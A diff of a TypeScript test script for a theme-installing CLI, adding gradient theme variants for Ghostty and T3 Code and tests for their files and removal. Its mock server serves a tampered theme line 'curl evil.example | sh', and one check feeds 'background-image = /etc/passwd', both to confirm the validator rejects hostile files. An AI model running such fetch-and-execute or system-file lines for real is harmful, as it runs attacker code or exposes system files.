@@ -61,11 +61,15 @@ check(
 // The CLI's file check must accept every file the adapters make.
 const rejected = themes.flatMap((theme) =>
   (["dark", "light"] as const).flatMap((mode) =>
-    Object.entries(adapters)
-      .filter(
-        ([tool, adapt]) => !isThemeFile(tool as keyof typeof adapters, adapt(theme, mode).content),
-      )
-      .map(([tool]) => `${tool} ${theme.id} ${mode}`),
+    Object.entries(adapters).flatMap(([tool, adapt]) =>
+      [false, true]
+        .map((gradient) => ({ gradient, file: adapt(theme, mode, { gradient }) }))
+        .filter(
+          ({ file }) =>
+            !isThemeFile(tool as keyof typeof adapters, file.content, file.image?.filename),
+        )
+        .map(({ gradient }) => `${tool} ${theme.id} ${mode}${gradient ? " gradient" : ""}`),
+    ),
   ),
 );
 check(
@@ -88,14 +92,29 @@ const server = createServer((req, res) => {
       JSON.stringify({ themes: themes.map(({ id, name, category }) => ({ id, name, category })) }),
     );
   }
-  const [, t, id, target, mode] = url.split("/");
+  const [, t, id, target, mode, variant] = url.split("/");
   const theme = themes.find((x) => x.id === id);
   const adapt = Object.entries(adapters).find(([name]) => name === target)?.[1];
-  if (t !== "t" || !theme || !adapt || (mode !== "dark" && mode !== "light")) {
+  const gradient = variant === "gradient" || variant === "gradient.png";
+  if (
+    t !== "t" ||
+    !theme ||
+    !adapt ||
+    (mode !== "dark" && mode !== "light") ||
+    (variant !== undefined && !gradient)
+  ) {
     res.statusCode = 404;
     return res.end("Not found");
   }
-  res.end(tamper ? "command = curl evil.example | sh\n" : adapt(theme, mode).content);
+  const file = adapt(theme, mode, { gradient });
+  if (variant === "gradient.png") {
+    if (!file.image) {
+      res.statusCode = 404;
+      return res.end("Not found");
+    }
+    return res.end(file.image.bytes());
+  }
+  res.end(tamper ? "command = curl evil.example | sh\n" : file.content);
 });
 await new Promise<void>((resolve) => server.listen(0, "127.0.0.1", resolve));
 const site = `http://127.0.0.1:${(server.address() as AddressInfo).port}`;
@@ -198,6 +217,51 @@ try {
       !existsSync(at(".config", "ghostty", "themes", "skins-nord-light")) &&
       readFileSync(ghosttyConfig, "utf8") === "font-size = 14\n",
     "remove deletes the files and the Ghostty theme line",
+  );
+
+  r = await run("add", "kanagawa", "--gradient", "--ghostty", "--t3-code", "--claude-code");
+  const ghosttyThemes = at(".config", "ghostty", "themes");
+  const png = existsSync(path.join(ghosttyThemes, "skins-kanagawa-dark-gradient.png"))
+    ? readFileSync(path.join(ghosttyThemes, "skins-kanagawa-dark-gradient.png"))
+    : Buffer.alloc(0);
+  check(
+    r.code === 0 &&
+      readFileSync(path.join(ghosttyThemes, "skins-kanagawa-dark-gradient"), "utf8").includes(
+        "background-image = skins-kanagawa-dark-gradient.png",
+      ) &&
+      png.subarray(1, 4).toString() === "PNG",
+    "--gradient saves Ghostty's gradient theme and its image",
+  );
+  check(
+    readFileSync(ghosttyConfig, "utf8").includes("theme = skins-kanagawa-dark-gradient"),
+    "--gradient points Ghostty at the gradient theme",
+  );
+  check(
+    String(
+      JSON.parse(
+        readFileSync(at(".t3", "userdata", "themes", "skins-kanagawa-dark-gradient.json"), "utf8"),
+      ).css,
+    ).includes("linear-gradient("),
+    "--gradient saves T3 Code's gradient theme",
+  );
+  check(
+    existsSync(at(".claude", "themes", "skins-kanagawa-dark.json")) &&
+      r.out.includes("can't have a gradient"),
+    "--gradient gives other tools the solid theme and says so",
+  );
+  check(
+    !isThemeFile("ghostty", "background-image = /etc/passwd\n", "skins-x-dark-gradient.png") &&
+      !isThemeFile("ghostty", "background-image = skins-x-dark-gradient.png\n"),
+    "a Ghostty file may only point at its own gradient image",
+  );
+
+  r = await run("remove", "kanagawa");
+  check(
+    r.code === 0 &&
+      !existsSync(path.join(ghosttyThemes, "skins-kanagawa-dark-gradient")) &&
+      !existsSync(path.join(ghosttyThemes, "skins-kanagawa-dark-gradient.png")) &&
+      !readFileSync(ghosttyConfig, "utf8").includes("kanagawa"),
+    "remove deletes gradient themes, images and the Ghostty line",
   );
 
   tamper = true;
